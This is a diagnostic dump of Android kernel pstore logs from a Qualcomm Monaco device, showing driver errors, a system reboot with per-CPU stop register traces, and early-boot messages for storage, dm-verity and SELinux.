+[-] PS| [   31.031917][   T95] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   31.188072][  T915] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   31.459065][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 531 (/system/bin/servicemanager)
+[-] PS| [   31.788969][  T915] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   31.878112][   T95] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   33.284644][  T292] icnss2_qmi: Invalid Hang Data details, Offset:0x0, Length:0x0
+[-] PS| [   35.104811][   T10] wlan_pld:pld_get_user_msi_assignment:2241:: Not supported on type 1
+[-] PS| [   35.104833][   T10] [kworke][0x368e0c4e7bb8][16:23:12.578330] qca_cld3_wlan: [10:E:TXRX] hif_print_hal_shadow_register_cfg: CONFIG_SHADOW_V2 not defined
+[-] PS| [   35.354675][   T10] [kworke][0x368e0c97add3][16:23:12.828172] qca_cld3_wlan: [10:E:QDF] __cds_get_context: Module ID 66 context is Null (via hdd_update_ol_config)
+[-] PS| [   35.357830][   T10] [kworke][0x368e0c989a69][16:23:12.831326] qca_cld3_wlan: [10:E:QDF] __cds_get_context: Module ID 66 context is Null (via cds_open)
+[-] PS| [   35.373460][   T10] [kworke][0x368e0c9d2e50][16:23:12.846952] qca_cld3_wlan: [10:F:WMA] WMA --> wmi_unified_attach - success
+[-] PS| [   35.384947][   T10] [kworke][0x368e0ca08be5][16:23:12.858440] qca_cld3_wlan: [10:E:QDF] htc_wait_target: Target Ready! TX resource : 2 size:2184, MaxMsgsPerHTCBundle = 1
+[-] PS| [   35.384981][   T10] [kworke][0x368e0ca08ed4][16:23:12.858479] qca_cld3_wlan: [10:E:QDF] htc_setup_target_buffer_assignments: SVS Index : 1 TX : 0x100 : alloc:2
+[-] PS| [   35.391437][ T1294] [kworke][0x368e0ca272f4][16:23:12.864934] qca_cld3_wlan: [1294:E:QDF] Cannot malloc 0 bytes @ policy_mgr_init_dbs_hw_mode:1566
+[-] PS| [   35.391966][ T1294] [kworke][0x368e0ca29aa4][16:23:12.865463] qca_cld3_wlan: [1294:E:WMA] wma_update_supported_bands: wrong supported band
+[-] PS| [   35.392100][ T1294] [kworke][0x368e0ca2a4c6][16:23:12.865598] qca_cld3_wlan: [1294:E:TIF] get_sar_flag: failed to parse sar falg
+[-] PS| [   35.392136][ T1294] [kworke][0x368e0ca2a685][16:23:12.865621] qca_cld3_wlan: [1294:E:TIF] init_deinit_populate_twt_cap_ext2: Extraction of twt capability failed
+[-] PS| [   35.392157][ T1294] [kworke][0x368e0ca2a90e][16:23:12.865655] qca_cld3_wlan: [1294:E:TIF] init_deinit_populate_dbs_or_sbs_cap_ext2: Extraction of twt capability failed
+[-] PS| [   35.392214][ T1294] [kworke][0x368e0ca2ad4f][16:23:12.865712] qca_cld3_wlan: [1294:E:QDF] copy_fw_abi_version_tlv: copy_fw_abi_version_tlv: INIT_CMD version: 1, 0, 0x5f414351, 0x4c4d, 0x0, 0x0
+[-] PS| [   35.408412][    T8] [kworke][0x368e0ca76c10][16:23:12.881908] qca_cld3_wlan: [8:E:QDF] ready_extract_init_status_tlv: ready_extract_init_status_tlv:0
+[-] PS| [   35.410843][    T8] [kworke][0x368e0ca82270][16:23:12.884340] qca_cld3_wlan: [8:E:HDD] __wlan_hdd_validate_mac_address: MAC is all zero (via hdd_update_tgt_cfg)
+[-] PS| [   35.424327][   T10] [kworke][0x368e0cac15b6][16:23:12.897824] qca_cld3_wlan: [10:E:WMI] send_action_oui_cmd_tlv: Invalid action id
+[-] PS| [   35.424593][   T10] [kworke][0x368e0cac2998][16:23:12.898089] qca_cld3_wlan: [10:E:QDF] Cannot malloc 0 bytes @ hdd_init_channel_avoidance:12616
+[-] PS| [   39.078141][  T333] rpmsg_trysend failed: -16
+[-] PS| [   39.136208][  T333] rpmsg_trysend failed: -16
+[-] PS| [   39.145626][  T333] rpmsg_trysend failed: -16
+[-] PS| [   39.218208][ T2227] bt_gpio_sw_ctrl not configured
+[-] PS| [   45.547648][   T66] [kworke][0x368e1841e6af][16:23:23.021143] qca_cld3_wlan: [66:E:WMI] wmi_unified_unregister_event_handler: event handler is not registered: evt id 0x1d01a
+[-] PS| [   45.551414][ T1705] [schedu][0x368e1842e8cc][16:23:23.024585] qca_cld3_wlan: [1705:E:SYS] Processing SYS MC STOP
+[-] PS| [   48.421402][  T916] st21nfc_dev_read: i2c_master_recv returned -107
+[-] PS| [   69.190969][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=255 now=1
+[-] PS| [   69.196425][  T471] bt541_ts_device 1-0020: bt541_ts_suspend start!
+[-] PS| [   69.251015][  T471] bt541_ts_device 1-0020: bt541_ts_suspend end 
+[-] PS| [   69.393616][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=1 now=1
+[-] PS| [   69.393657][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4118] do not do bt541_ts_suspend
+[-] PS| [   70.241708][ T2973] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [   99.368842][    T0] msm_rpm_flush_requests: Error: more than 24 requests are buffered
+[-] PS| [  152.231491][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4082] Screen on took ,pannel power on,allow_tn_enable_flag=1,last=1 now=2
+[-] PS| [  152.236800][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4095] do not do bt541_ts_resume
+[-] PS| [  152.533710][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4082] Screen on took ,pannel power on,allow_tn_enable_flag=1,last=2 now=2
+[-] PS| [  152.534017][   T10] bt541_ts_device 1-0020: bt541_ts_resume start 
+[-] PS| [  152.660790][  T558] bt541_ts_device 1-0020: bt541_touch_work: Failed to occupy work lock
+[-] PS| [  152.762358][   T10] bt541_ts_device 1-0020: bt541_ts_resume end info->work_state=0
+[-] PS| [  153.279532][ T2973] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [  326.992225][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=2 now=1
+[-] PS| [  326.999694][  T471] bt541_ts_device 1-0020: bt541_ts_suspend start!
+[-] PS| [  327.054289][  T471] bt541_ts_device 1-0020: bt541_ts_suspend end 
+[-] PS| [  327.196905][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=1 now=1
+[-] PS| [  327.196942][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4118] do not do bt541_ts_suspend
+[-] PS| [  327.279010][ T2973] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [  726.774521][  T349] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  726.826711][ T1008] [vndbin][0x369123eb5ff7][16:34:44.300201] qca_cld3_wlan: [1008:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [  726.826818][ T1008] [vndbin][0x369123eb66f3][16:34:44.300293] qca_cld3_wlan: [1008:E:QDF] __cds_get_context: Module ID 61 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [  726.826838][ T1008] [vndbin][0x369123eb69ea][16:34:44.300333] qca_cld3_wlan: [1008:E:QDF] __cds_get_context: Module ID 71 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [  726.851696][ T1008] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr before_shutdown event. response result: 1
+[-] PS| [  726.851739][ T1008] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [  726.915375][  T471] bt541_ts_device[zinitix_panel_notifier_cb: 4122] [touch]zinitix_panel_notifier_cb(DRM_PANEL_EVENT_FPS_CHANGE)+
+[-] PS| [  726.915768][  T471] tag mismatch entry->tag:1 tag:2
+[-] PS| [  727.203070][  T349] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.208800][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.209361][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.210085][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.210420][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.210675][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.210958][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.211179][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.211356][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.212194][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.212508][  T342] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  727.320164][   T66] [kworke][0x3691247bf0ea][16:34:44.793653] qca_cld3_wlan: [66:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [  727.357886][ T1008] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr after_shutdown event. response result: 1
+[-] PS| [  727.357928][ T1008] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [  729.024854][ T1334] dwc3 4e00000.dwc3: request 0000000000000000 was not queued to ep0out
+[-] PS| [  734.710649][    T1] sysrq: Kill All Tasks
+[-] PS| [  734.717160][    T1] init: sync() after umount...
+[-] PS| [  734.717492][    T1] init: sync() after umount took0ms
+[-] PS| [  734.721943][ T1391] printk: rmt_storage: 4 output lines suppressed due to ratelimiting
+[-] PS| [  734.727062][  T899] adsprpc: fastrpc_pm_relax: ch type 1, tgid 583
+[-] PS| [  734.821071][    T1] QDL: qcom_dload_reboot:  cmd shell, 0
+[-] PS| [  734.821137][    T1] QDL: set_download_mode: mode = 0
+[-] PS| [  734.827272][    T1] bt541_ts_device 1-0020: bt541_ts_shutdown++
+[-] PS| [  734.827485][    T1] bt541_ts_device[zinitix_shutdown_power_control: 1312] zinitix_shutdown_power down success
+[-] PS| [  734.827517][    T1] bt541_ts_device 1-0020: bt541_ts_shutdown--
+[-] PS| [  734.827882][    T1] arm-smmu 59a0000.kgsl-smmu: disabling translation
+[-] PS| [  734.874612][    T1] msm_geni_serial 4a94000.qcom,qup_uart: msm_geni_serial_driver_shutdown called 1
+[-] PS| [  734.875410][    T1] msm_geni_serial 4a94000.qcom,qup_uart: msm_geni_serial_remove driver removed 1
+[-] PS| [  734.875545][    T1] arm-smmu c600000.apps-smmu: disabling translation
+[-] PS| [  734.880502][    T1] reboot: Restarting system with command 'shell'
+[-] PS| [  734.880592][    C2] VendorHooks: CPU2: stopping
+[-] PS| [  734.880624][    C2] CPU: 2 PID: 0 Comm: swapper/2 Tainted: G        W  OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [  734.880657][    C2] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [  734.880681][    C2] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [  734.880711][    C2] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  734.880752][    C2] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [  734.880780][    C2] sp : ffffffc00820bd40
+[-] PS| [  734.880800][    C2] x29: ffffffc00820bd80 x28: 000000000682aaab x27: 000000000025e68e
+[-] PS| [  734.880847][    C2] x26: 0000368de42297b5 x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [  734.880886][    C2] x23: 0000000000000002 x22: 000036912d22e89d x21: ffffff8014807240
+[-] PS| [  734.880925][    C2] x20: ffffff806f2c1240 x19: ffffff80031c4800 x18: ffffffc0080f7020
+[-] PS| [  734.880964][    C2] x17: ffffff806f2b53e8 x16: 000000ab5dbbdb00 x15: 000000ab5dbbdb00
+[-] PS| [  734.881001][    C2] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [  734.881039][    C2] x11: 0000000000000000 x10: 000000000003bb5c x9 : ffffffd2ed859500
+[-] PS| [  734.881077][    C2] x8 : 00000000000000e0 x7 : 000000ab164cf934 x6 : ffffffd2e976e000
+[-] PS| [  734.881114][    C2] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 000000000015635d
+[-] PS| [  734.881151][    C2] x2 : ffffff806f2c1240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [  734.881190][    C2] Call trace:
+[-] PS| [  734.881212][    C2]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  734.881241][    C2]  do_idle+0x300/0x598
+[-] PS| [  734.881271][    C2]  cpu_startup_entry+0x84/0x90
+[-] PS| [  734.881297][    C2]  secondary_start_kernel+0x294/0x314
+[-] PS| [  734.881328][    C2]  __secondary_switched+0x9c/0xa0
+[-] PS| [  734.881362][    C1] VendorHooks: CPU1: stopping
+[-] PS| [  734.881391][    C1] CPU: 1 PID: 0 Comm: swapper/1 Tainted: G        W  OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [  734.881422][    C1] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [  734.881445][    C1] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [  734.881475][    C1] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  734.881504][    C1] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [  734.881531][    C1] sp : ffffffc0080f3d40
+[-] PS| [  734.881550][    C1] x29: ffffffc0080f3d80 x28: 000000000682aaab x27: 000000000025e68e
+[-] PS| [  734.881591][    C1] x26: 0000368de42297b5 x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [  734.881631][    C1] x23: 0000000000000001 x22: 000036912d22e896 x21: ffffff8014807240
+[-] PS| [  734.881670][    C1] x20: ffffff806f2a4240 x19: ffffff80031c1200 x18: ffffffc0080f5020
+[-] PS| [  734.881709][    C1] x17: ffffff806f2983e8 x16: 000000ab5d7ed200 x15: 000000ab5d7ed200
+[-] PS| [  734.881749][    C1] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [  734.881786][    C1] x11: 0000000000000000 x10: 00000000000543ec x9 : ffffffd2ed859500
+[-] PS| [  734.881824][    C1] x8 : 00000000000000e0 x7 : 000000ab164cf934 x6 : ffffffd2e976e000
+[-] PS| [  734.881862][    C1] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 0000000000163a0d
+[-] PS| [  734.881900][    C1] x2 : ffffff806f2a4240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [  734.881938][    C1] Call trace:
+[-] PS| [  734.881957][    C1]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  734.881985][    C1]  do_idle+0x300/0x598
+[-] PS| [  734.882011][    C1]  cpu_startup_entry+0x84/0x90
+[-] PS| [  734.882038][    C1]  secondary_start_kernel+0x294/0x314
+[-] PS| [  734.882066][    C1]  __secondary_switched+0x9c/0xa0
+[-] PS| [  734.882096][    C3] VendorHooks: CPU3: stopping
+[-] PS| [  734.882125][    C3] CPU: 3 PID: 0 Comm: swapper/3 Tainted: G        W  OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [  734.882155][    C3] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [  734.882176][    C3] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [  734.882205][    C3] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  734.882235][    C3] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [  734.882261][    C3] sp : ffffffc008213d40
+[-] PS| [  734.882282][    C3] x29: ffffffc008213d80 x28: 000000000682aaab x27: 000000000025e68e
+[-] PS| [  734.882324][    C3] x26: 0000368de42297b5 x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [  734.882362][    C3] x23: 0000000000000003 x22: 000036912d22e8a1 x21: ffffff8014807240
+[-] PS| [  734.882402][    C3] x20: ffffff806f2de240 x19: ffffff80031c0000 x18: ffffffc0080f9020
+[-] PS| [  734.882440][    C3] x17: ffffff806f2d23e8 x16: 000000ab5dbbdb00 x15: ffffff806f2d2b88
+[-] PS| [  734.882480][    C3] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [  734.882518][    C3] x11: 0000000000000000 x10: 000000000004b308 x9 : ffffffd2ed859500
+[-] PS| [  734.882556][    C3] x8 : 00000000000000e0 x7 : 000000ab1a1d8934 x6 : ffffffd2e976e000
+[-] PS| [  734.882595][    C3] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 000000000014f609
+[-] PS| [  734.882632][    C3] x2 : ffffff806f2de240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [  734.882672][    C3] Call trace:
+[-] PS| [  734.882691][    C3]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  734.882719][    C3]  do_idle+0x300/0x598
+[-] PS| [  734.882745][    C3]  cpu_startup_entry+0x84/0x90
+[-] PS| [  734.882772][    C3]  secondary_start_kernel+0x294/0x314
+[-] PS| [  734.882800][    C3]  __secondary_switched+0x9c/0xa0
+[-] pstore: /sys/fs/pstore/console-ramoops-0 tail done (400 of 596 lines)
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 -> 65535 bytes, dumping tail
+[-] PS| <6>[    1.240648][   T10] gpu_cx_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.240703][   T10] gpu_gx_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.241306][   T10] pm5100_s1_level_ao: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.262055][   T10] mdss_core_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.265401][   T10] pm5100_l3_level: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.266906][   T10] pm5100_l3_level_ao: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.294161][   T10] qcom-clk-smd-rpm soc:qcom,rpmcc: Registered RPM clocks
+[-] PS| <6>[    1.295271][   T10] pm5100_l4_level: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.312737][   T10] gcc-monaco 1400000.clock-controller: Registered GCC clocks
+[-] PS| <6>[    1.315359][   T10] pm5100_l5_level: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.320897][   T10] pm5100_l25: supplied by pm5100_l12
+[-] PS| <3>[    1.335786][   T10] qti_hwkm_probe 1293:HWKM probe ends
+[-] PS| <3>[    1.336898][   T10] qcom-cpufreq-hw f521000.qcom,cpufreq-hw: IRQ index 0 not found
+[-] PS| <6>[    1.337950][   T10] cpu cpu0: EM: created perf domain
+[-] PS| <6>[    1.339269][   T10] qnoc-monaco soc:interconnect: Registered Monaco ICC
+[-] PS| <6>[    1.339788][   T10] qnoc-monaco soc:interconnect@0: Registered Monaco ICC
+[-] PS| <6>[    1.340419][   T10] qnoc-monaco soc:interconnect@1: Registered Monaco ICC
+[-] PS| <6>[    1.341796][   T10] qnoc-monaco 1880000.interconnect: Registered Monaco ICC
+[-] PS| <6>[    1.342393][   T10] qnoc-monaco 1900000.interconnect: Registered Monaco ICC
+[-] PS| <6>[    1.343440][   T10] qnoc-monaco 4480000.interconnect: Registered Monaco ICC
+[-] PS| <6>[    1.346474][   T10] disp_cc-monaco 5f00000.clock-controller: Registered DISP CC clocks
+[-] PS| <4>[    1.348617][   T10] qcom-bwmon: Zone thres larger than hw limit: hi:97 med:400 lo:0
+[-] PS| <5>[    1.352093][   T10] arm-smmu c600000.apps-smmu: probing hardware configuration...
+[-] PS| <5>[    1.352121][   T10] arm-smmu c600000.apps-smmu: SMMUv2 with:
+[-] PS| <5>[    1.352141][   T10] arm-smmu c600000.apps-smmu: 	stage 1 translation
+[-] PS| <5>[    1.352150][   T10] arm-smmu c600000.apps-smmu: 	non-coherent table walk
+[-] PS| <5>[    1.352158][   T10] arm-smmu c600000.apps-smmu: 	(IDR0.CTTW overridden by FW configuration)
+[-] PS| <5>[    1.352168][   T10] arm-smmu c600000.apps-smmu: 	stream matching with 40 register groups
+[-] PS| <5>[    1.352183][   T10] arm-smmu c600000.apps-smmu: 	50 context banks (0 stage-2 only)
+[-] PS| <5>[    1.352209][   T10] arm-smmu c600000.apps-smmu: 	Supported page sizes: 0x61311000
+[-] PS| <5>[    1.352219][   T10] arm-smmu c600000.apps-smmu: 	Stage-1: 36-bit VA -> 36-bit IPA
+[-] PS| <6>[    1.356368][   T10] geni_se_qup 4ac0000.qcom,qupv3_0_geni_se: Adding to iommu group 0
+[-] PS| <3>[    1.361753][   T10] qcom_geni_serial 4a98000.qcom,qup_uart: qcom_geni_serial_probe, Console Disabled
+[-] PS| <6>[    1.361977][   T10] irq: IRQ155: trimming hierarchy from :soc:interrupt-controller@f200000-1
+[-] PS| <6>[    1.370126][   T10] sdhci_msm 4744000.sdhci: Adding to iommu group 1
+[-] PS| <4>[    1.371278][   T10] sdhci_msm 4744000.sdhci: nvmem cell get failed
+[-] PS| <4>[    1.384742][   T10] sdhci_msm 4744000.sdhci: TCXO clk not present (-2)
+[-] PS| <3>[    1.384774][   T10] sdhci_msm 4744000.sdhci: Failed to get bus_scale data
+[-] PS| <6>[    1.487660][   T10] sdhci_msm 4744000.sdhci: Found QC Inline Crypto Engine (ICE) v3.2.0
+[-] PS| <6>[    1.487699][   T10] mmc0: CQHCI version 5.10
+[-] PS| <6>[    1.520439][   T10] mmc0: SDHCI controller on 4744000.sdhci [4744000.sdhci] using ADMA 64-bit
+[-] PS| <6>[    1.520460][   T10] sdhci_msm 4744000.sdhci: mmc0: CQE init: success
+[-] PS| <6>[    1.584028][   T38] mmc0: Command Queue Engine enabled
+[-] PS| <6>[    1.584054][   T38] mmc0: new HS400 Enhanced strobe MMC card at address 0001
+[-] PS| <6>[    1.584606][   T38] mmcblk0: mmc0:0001 JUBNTA 29.3 GiB 
+[-] PS| <6>[    1.587890][   T38]  mmcblk0: p1 p2 p3 p4 p5 p6 p7 p8 p9 p10 p11 p12 p13 p14 p15 p16 p17 p18 p19 p20 p21 p22 p23 p24 p25 p26 p27 p28 p29 p30 p31 p32 p33 p34 p35 p36 p37 p38 p39 p40 p41 p42 p43 p44 p45 p46 p47 p48 p49 p50 p51 p52 p53 p54 p55 p56 p57 p58 p59 p60 p61 p62
+[-] PS| <6>[    1.591756][   T38] mmcblk0boot0: mmc0:0001 JUBNTA 4.00 MiB 
+[-] PS| <6>[    1.593488][   T38] mmcblk0boot1: mmc0:0001 JUBNTA 4.00 MiB 
+[-] PS| <6>[    1.594508][   T38] mmcblk0rpmb: mmc0:0001 JUBNTA 4.00 MiB, chardev (235:0)
+[-] PS| <6>[    1.601676][    T1] EXT4-fs (mmcblk0p24): mounted filesystem with ordered data mode. Opts: discard. Quota mode: none.
+[-] PS| <6>[    1.633156][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.642332][    T1] EXT4-fs (dm-6): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.642362][    T1] EXT4-fs (dm-6): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.651733][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.660604][    T1] EXT4-fs (dm-7): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.660635][    T1] EXT4-fs (dm-7): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.664040][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.671626][    T1] EXT4-fs (dm-8): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.671658][    T1] EXT4-fs (dm-8): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.675083][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.684083][    T1] EXT4-fs (dm-9): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.684112][    T1] EXT4-fs (dm-9): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.687570][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.702174][    T1] EXT4-fs (dm-10): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.702205][    T1] EXT4-fs (dm-10): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.705529][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.711319][    T1] EXT4-fs (dm-11): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.711350][    T1] EXT4-fs (dm-11): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <4>[    1.712894][    T1] EXT4-fs (mmcblk0p26): Ignoring removed nomblk_io_submit option
+[-] PS| <4>[    1.713753][    T1] EXT4-fs (mmcblk0p26): warning: mounting unchecked fs, running e2fsck is recommended
+[-] PS| <6>[    1.714166][    T1] EXT4-fs (mmcblk0p26): mounted filesystem without journal. Opts: errors=remount-ro,nomblk_io_submit. Quota mode: none.
+[-] PS| <14>[    1.729722][    T1] e2fsck: executing /system/bin/e2fsck failed: No such file or directory
+[-] PS| <6>[    1.729746][  T134] init (134) used greatest stack depth: 11328 bytes left
+[-] PS| <14>[    1.729787][    T1] e2fsck: e2fsck terminated by exit(255)
+[-] PS| <14>[    1.729787][    T1] 
+[-] PS| <6>[    1.731299][    T1] EXT4-fs (mmcblk0p26): mounted filesystem without journal. Opts: discard. Quota mode: none.
+[-] PS| <4>[    1.770552][    T1] printk: init: 184 output lines suppressed due to ratelimiting
+[-] PS| <14>[    1.925358][    T1] init: [libfs_mgr]dt_fstab: Skip disabled entry for partition vendor
+[-] PS| <14>[    1.925476][    T1] init: [libfs_mgr]dt_fstab: Skip disabled entry for partition system
+[-] PS| <14>[    1.937476][    T1] init: Opening SELinux policy
+[-] PS| <14>[    1.941561][    T1] init: Falling back to standard signature check. TODO implementent support for fsverity SEPolicy.
+[-] PS| <14>[    1.941743][    T1] init: Error: Apex SEPolicy failed signature check
+[-] PS| <14>[    1.941836][    T1] init: Loading APEX Sepolicy from /system/etc/selinux/apex/SEPolicy.zip
+[-] PS| <11>[    1.942003][    T1] init: Failed to open package /system/etc/selinux/apex/SEPolicy.zip: No such file or directory
+[-] PS| <14>[    1.956450][    T1] init: Loading SELinux policy
+[-] PS| <6>[    1.997440][    T1] SELinux:  Permission bpf in class capability2 not defined in policy.
+[-] PS| <6>[    1.997463][    T1] SELinux:  Permission checkpoint_restore in class capability2 not defined in policy.
+[-] PS| <6>[    1.997484][    T1] SELinux:  Permission bpf in class cap2_userns not defined in policy.
+[-] PS| <6>[    1.997489][    T1] SELinux:  Permission checkpoint_restore in class cap2_userns not defined in policy.
+[-] PS| <6>[    1.997614][    T1] SELinux:  Class mctp_socket not defined in policy.
+[-] PS| <6>[    1.997629][    T1] SELinux: the above unknown classes and permissions will be denied
+[-] PS| <6>[    2.003676][    T1] SELinux:  policy capability network_peer_controls=1
+[-] PS| <6>[    2.003701][    T1] SELinux:  policy capability open_perms=1
+[-] PS| <6>[    2.003706][    T1] SELinux:  policy capability extended_socket_class=1
+[-] PS| <6>[    2.003711][    T1] SELinux:  policy capability always_check_network=0
+[-] PS| <6>[    2.003715][    T1] SELinux:  policy capability cgroup_seclabel=0
+[-] PS| <6>[    2.003720][    T1] SELinux:  policy capability nnp_nosuid_transition=1
+[-] PS| <6>[    2.003725][    T1] SELinux:  policy capability genfs_seclabel_symlinks=0
+[-] PS| <6>[    2.003729][    T1] SELinux:  policy capability ioctl_skip_cloexec=0
+[-] PS| <5>[    2.239104][   T54] audit: type=1403 audit(3123377.543:2): auid=4294967295 ses=4294967295 lsm=selinux res=1
+[-] PS| <14>[    2.250082][    T1] selinux: SELinux: Loaded file_contexts
+[-] PS| <14>[    2.250109][    T1] selinux: 
+[-] PS| <5>[    2.265833][   T54] audit: type=1404 audit(3123377.571:3): enforcing=1 old_enforcing=0 auid=4294967295 ses=4294967295 enabled=1 old-enabled=1 lsm=selinux res=1
+[-] PS| <14>[    2.290359][    T1] init: init second stage started!
+[-] PS| <14>[    2.384841][    T1] init: Using Android DT directory /proc/device-tree/firmware/android/
+[-] PS| <11>[    2.386151][    T1] init: Init cannot set 'ro.boot.hardware' to 'dace': Read-only property was already set
+[-] PS| <12>[    2.400337][    T1] init: Couldn't load property file '/vendor/default.prop': open() failed: No such file or directory: No such file or directory
+[-] PS| <11>[    2.404740][    T1] init: Do not have permissions to set 'persist.backup.ntpServer' to '0.pool.ntp.org' in property file '/vendor/build.prop': SELinux permission check failed
+[-] PS| <12>[    2.404862][    T1] init: Overriding previous property 'dalvik.vm.heapstartsize':'32m' with new value '8m'
+[-] PS| <12>[    2.404904][    T1] init: Overriding previous property 'dalvik.vm.heapsize':'256m' with new value '128m'
+[-] PS| <12>[    2.404956][    T1] init: Overriding previous property 'dalvik.vm.heapminfree':'8m' with new value '6m'
